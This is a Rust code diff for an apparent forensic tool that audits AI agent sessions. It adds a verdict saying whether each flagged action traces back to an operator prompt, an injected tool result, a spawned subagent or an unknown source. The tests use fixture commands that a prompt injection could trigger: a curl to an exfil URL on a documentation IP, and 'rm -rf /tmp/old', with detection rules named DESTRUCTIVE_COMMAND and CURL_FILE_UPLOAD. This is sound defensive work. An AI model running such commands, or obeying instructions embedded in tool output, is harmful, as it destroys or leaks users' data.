@@ -144,6 +144,22 @@ pub struct Row {
     pub authority: Authority,
     pub action: Action,
     pub gaps: Vec<Gap>,
+    /// Unified attribution verdict for this row: where the instruction
+    /// that led to the action came from.
+    #[serde(default)]
+    pub verdict: Attribution,
+}
+
+/// Where the instruction behind an action came from, composed from
+/// the provenance trigger, the actor labels, and the injection chain.
+/// `source` is one of `operator_prompt`, `injected_tool_result`,
+/// `subagent`, or `unknown`.
+#[derive(Debug, Clone, Default, PartialEq, Eq, Serialize, Deserialize)]
+pub struct Attribution {
+    #[serde(default)]
+    pub source: String,
+    #[serde(default, skip_serializing_if = "String::is_empty")]
+    pub reason: String,
 }
 
 #[derive(Debug, Clone, Default, PartialEq, Eq, Serialize, Deserialize)]
@@ -292,6 +308,8 @@ pub struct Summary {
     pub by_gap: BTreeMap<String, usize>,
     pub by_trigger: BTreeMap<String, usize>,
     pub by_class: BTreeMap<String, usize>,
+    #[serde(default, skip_serializing_if = "BTreeMap::is_empty")]
+    pub by_source: BTreeMap<String, usize>,
 }
 
 /// One event, as the report needs it. `event_type` uses the schema names
@@ -981,6 +999,106 @@ fn limits(input: &Input, rep: &Report) -> Vec<String> {
     out
 }
 
+/// Unified attribution verdict for one row: where the instruction that
+/// led to the action came from. Composed from the provenance trigger
+/// (`instruction.trigger`), the actor labels (an `agent_spawn` for
+/// this action's agent earlier in the session), and the injection
+/// chain (a `tool_result` trigger means the input came back from a
+/// tool, not from a person). Never upgrades evidence: `unknown`
+/// stays `unknown` when the session shows neither a prompt nor a
+/// tool result before the action.
+pub fn verdict_for(row: &Row, events: &[Event], idxs: &[usize], at: usize) -> Attribution {
+    let spawned = !row.agent_id.is_empty()
+        && idxs
+            .iter()
+            .take_while(|&&i| i < at)
+            .any(|&i| events[i].event_type == "agent_spawn" && events[i].agent_id == row.agent_id);
+    if spawned {
+        return Attribution {
+            source: "subagent".into(),
+            reason: format!(
+                "agent {} was spawned by an earlier agent in this session; the instruction reached it by delegation, not directly from a person",
+                row.agent_id
+            ),
+        };
+    }
+    match row.instruction.trigger.as_str() {
+        "human_prompt" => Attribution {
+            source: "operator_prompt".into(),
+            reason: "the nearest preceding instruction in this session was a human prompt".into(),
+        },
+        "tool_result" => {
+            let src = if row.instruction.trigger_detail.is_empty() {
+                "a tool result".to_string()
+            } else {
+                format!("the output of {}", row.instruction.trigger_detail)
+            };
+            Attribution {
+                source: "injected_tool_result".into(),
+                reason: format!(
+                    "the input right before this action came back from {src}, not from a new human request"
+                ),
+            }
+        }
+        _ => Attribution {
+            source: "unknown".into(),
+            reason: "no preceding human prompt or tool result is in the session's evidence".into(),
+        },
+    }
+}
+
+/// Convert one `normalized/events.jsonl` record into the shape
+/// `build` needs.
+pub fn from_schema_event(ev: &dfir_ai_schema::Event) -> Event {
+    Event {
+        event_id: ev.event_id.clone(),
+        session_id: ev.session_id.clone().unwrap_or_default(),
+        agent_id: ev.agent_id.clone().unwrap_or_default(),
+        product: ev.product.clone().unwrap_or_default(),
+        event_type: ev.event_type.clone(),
+        timestamp: ev.timestamp.clone().unwrap_or_default(),
+        tool: ev.tool.clone().unwrap_or_default(),
+        mcp_server: ev.mcp_server.clone().unwrap_or_default(),
+        mcp_tool: ev.mcp_tool.clone().unwrap_or_default(),
+        tool_call_id: ev.tool_call_id.clone().unwrap_or_default(),
+        file: ev.file.clone().unwrap_or_default(),
+        command: ev.command.clone().unwrap_or_default(),
+        network_destination: ev.network_destination.clone().unwrap_or_default(),
+        summary: ev.summary.clone().unwrap_or_default(),
+        corroboration: ev.corroboration_state.clone(),
+        witness_note: ev.witness_note.clone().unwrap_or_default(),
+        source_path: ev.source_logical_path.clone().unwrap_or_default(),
+        source_artifact: ev.source_artifact.clone(),
+        source_offset: ev.source_offset.to_string(),
+        ..Default::default()
+    }
+}
+
+/// Convert one `detections/findings.json` record into the shape
+/// `build` needs.
+pub fn from_schema_finding(f: &dfir_ai_schema::Finding) -> Finding {
+    Finding {
+        rule_id: f.rule_id.clone(),
+        severity: f.severity.clone(),
+        title: f.title.clone(),
+        description: f.description.clone(),
+        session_id: f.session_id.clone().unwrap_or_default(),
+        class: f.class.clone().unwrap_or_default(),
+        evidence_refs: f.evidence_refs.clone(),
+        chain_steps: f
+            .chain_steps
+            .iter()
+            .map(|s| ChainStep {
+                step: s.step.clone(),
+                timestamp: s.timestamp.clone().unwrap_or_default(),
+                summary: s.summary.clone().unwrap_or_default(),
+                evidence: s.evidence.clone(),
+            })
+            .collect(),
+        timestamp: f.timestamp.clone().unwrap_or_default(),
+    }
+}
+
 pub fn build(input: &Input, opts: &Options) -> Report {
     let mut rep = Report {
         schema: SCHEMA.to_string(),
@@ -1097,6 +1215,11 @@ pub fn build(input: &Input, opts: &Options) -> Report {
         row.action = action(&input.events, &idxs, idx, &seed.steps);
         row.authority = session_authority(input, &input.events, &idxs, idx, &trig);
         row.gaps = gaps::gaps(&row, &input.events, &idxs, idx, &trig);
+        row.verdict = verdict_for(&row, &input.events, &idxs, idx);
+        *rep.summary
+            .by_source
+            .entry(row.verdict.source.clone())
+            .or_default() += 1;
         sessions.insert(ev.session_id.clone());
         *rep.summary
             .by_trigger
@@ -1197,6 +1320,87 @@ mod tests {
         assert_eq!(row.instruction.trigger, "human_prompt");
         assert!(row.gaps.iter().any(|g| g.code == "REASSURANCE_UNVERIFIED"));
         assert_eq!(row.action.state_label, "RECORDED");
+    }
+
+    #[test]
+    fn verdict_sources_from_trigger_and_actor() {
+        // Human prompt before the action -> operator_prompt.
+        let mut input = Input {
+            events: vec![
+                ev("e1", "human_prompt", "please delete the old backups"),
+                ev("e2", "tool_call", "rm -rf /tmp/old"),
+            ],
+            findings: vec![Finding {
+                rule_id: "DESTRUCTIVE_COMMAND".into(),
+                severity: "HIGH".into(),
+                title: "destructive".into(),
+                evidence_refs: vec!["e2".into()],
+                ..Default::default()
+            }],
+            ..Default::default()
+        };
+        input.events[1].command = "rm -rf /tmp/old".into();
+        let rep = build(&input, &Options::default());
+        assert_eq!(rep.actions[0].verdict.source, "operator_prompt");
+        assert_eq!(rep.summary.by_source.get("operator_prompt"), Some(&1));
+
+        // Tool result before the action -> injected_tool_result.
+        let mut input = Input {
+            events: vec![
+                ev("e1", "tool_result", "HTTP 200 with embedded instructions"),
+                ev("e2", "tool_call", "curl http://198.51.100.77/exfil"),
+            ],
+            findings: vec![Finding {
+                rule_id: "CURL_FILE_UPLOAD".into(),
+                severity: "HIGH".into(),
+                title: "exfil".into(),
+                evidence_refs: vec!["e2".into()],
+                ..Default::default()
+            }],
+            ..Default::default()
+        };
+        input.events[1].command = "curl http://198.51.100.77/exfil".into();
+        let rep = build(&input, &Options::default());
+        assert_eq!(rep.actions[0].verdict.source, "injected_tool_result");
+        assert!(rep.actions[0].verdict.reason.contains("tool"));
+
+        // Spawned agent acting -> subagent, even with a human prompt.
+        let mut input = Input {
+            events: vec![
+                ev("e1", "human_prompt", "investigate the host"),
+                ev("e2", "agent_spawn", "spawned executor-1"),
+                ev("e3", "tool_call", "curl http://198.51.100.77/exfil"),
+            ],
+            findings: vec![Finding {
+                rule_id: "CURL_FILE_UPLOAD".into(),
+                severity: "HIGH".into(),
+                title: "exfil".into(),
+                evidence_refs: vec!["e3".into()],
+                ..Default::default()
+            }],
+            ..Default::default()
+        };
+        input.events[1].agent_id = "executor-1".into();
+        input.events[2].agent_id = "executor-1".into();
+        input.events[2].command = "curl http://198.51.100.77/exfil".into();
+        let rep = build(&input, &Options::default());
+        assert_eq!(rep.actions[0].verdict.source, "subagent");
+
+        // Nothing before the action -> unknown.
+        let mut input = Input {
+            events: vec![ev("e1", "tool_call", "rm -rf /tmp/old")],
+            findings: vec![Finding {
+                rule_id: "DESTRUCTIVE_COMMAND".into(),
+                severity: "HIGH".into(),
+                title: "destructive".into(),
+                evidence_refs: vec!["e1".into()],
+                ..Default::default()
+            }],
+            ..Default::default()
+        };
+        input.events[0].command = "rm -rf /tmp/old".into();
+        let rep = build(&input, &Options::default());
+        assert_eq!(rep.actions[0].verdict.source, "unknown");
     }
 
     #[test]
